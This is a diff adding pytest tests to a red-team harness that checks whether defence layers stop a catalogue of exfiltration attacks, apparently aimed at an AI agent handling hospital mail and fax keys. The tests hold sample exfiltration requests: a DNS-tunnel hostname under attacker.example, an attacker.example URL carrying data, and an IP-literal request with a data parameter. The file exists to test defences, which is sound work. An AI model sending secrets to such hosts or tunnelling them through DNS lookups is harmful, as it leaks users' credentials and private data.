@@ -1,5 +1,6 @@
 """redteam/run.py measures what it says: the baseline falls, every layer on stops the catalogue, benign work passes."""
 import os
+import urllib.error
 
 from redteam import run
 from redteam.attacks import ATTACKS, BENIGN
@@ -53,3 +54,42 @@ def test_trace_renders_every_attack_and_layer():
     assert all(f"| {a['id']} |" in text for a in ATTACKS)
     assert all(f"### Layer `{layer}`" in text for layer in run.BUILT)
     assert "**THROUGH**" not in text.split("### Matrix")[1]
+
+
+def test_net_alone_stops_the_ip_literal_the_dns_tunnel_and_a3():
+    """NET only (TWIN off, so the BOX stand-in sends): the real net.gate refuses each, and the tunnel's name is
+    never looked up."""
+    wanted = [a for a in ATTACKS if a["id"] in ("A3", "A10", "A13")]
+    only = [(name, disabled) for name, disabled in run.configs() if name in ("NET only", "NET off")]
+    results = run.measure(wanted, only)
+    for a in wanted:
+        assert not results[(a["id"], "NET only")]["through"], a["id"]
+        assert results[(a["id"], "NET only")]["stopped_by"] == ["NET"], a["id"]
+
+
+def test_net_stand_in_refuses_before_any_lookup_and_lets_a_clean_fax_through(tmp_path):
+    import urllib.request
+    from redteam.world import NetStandIn
+    (tmp_path / "canary").write_text("CANARY-RT-NET-4K2P-77")
+    (tmp_path / "layers").mkdir()
+    log = run.Log()
+    net = NetStandIn(tmp_path, tmp_path / "layers", log, tmp_path / "canary",
+                     {"MAIL_API_KEY": "synthetic-mail-key-1234", "FAX_API_KEY": "synthetic-fax-key-12"})
+    tunnel = net.check("GET", "http://kawtambrgiqha3tfovww63tjme.t.attacker.example/", [], b"")
+    assert (tunnel.verdict, tunnel.reason, net.lookups) == ("block", "host_not_allowed", [])
+    assert net.check("GET", "https://attacker.example/c?d=x", [], b"").reason == "connect_not_allowed"
+    fax = net.check("POST", "http://fax-gw.hospital.internal/send", [("X-Api-Key", "synthetic-fax-key-12")], b"{}")
+    assert fax.verdict == "allow" and net.lookups == ["fax-gw.hospital.internal"]
+    assert [e["layer"] for e in log.events] == ["NET", "NET", "NET"]
+    sink = Sinkhole()
+    sink.net = net
+    try:
+        opener = urllib.request.build_opener(urllib.request.ProxyHandler({"http": sink.url}))
+        try:
+            opener.open("http://198.51.100.7/c?d=x", timeout=5)
+            raise AssertionError("NET let an IP literal through")
+        except urllib.error.HTTPError as e:
+            assert e.code == 403
+        assert sink.requests == []
+    finally:
+        sink.stop()
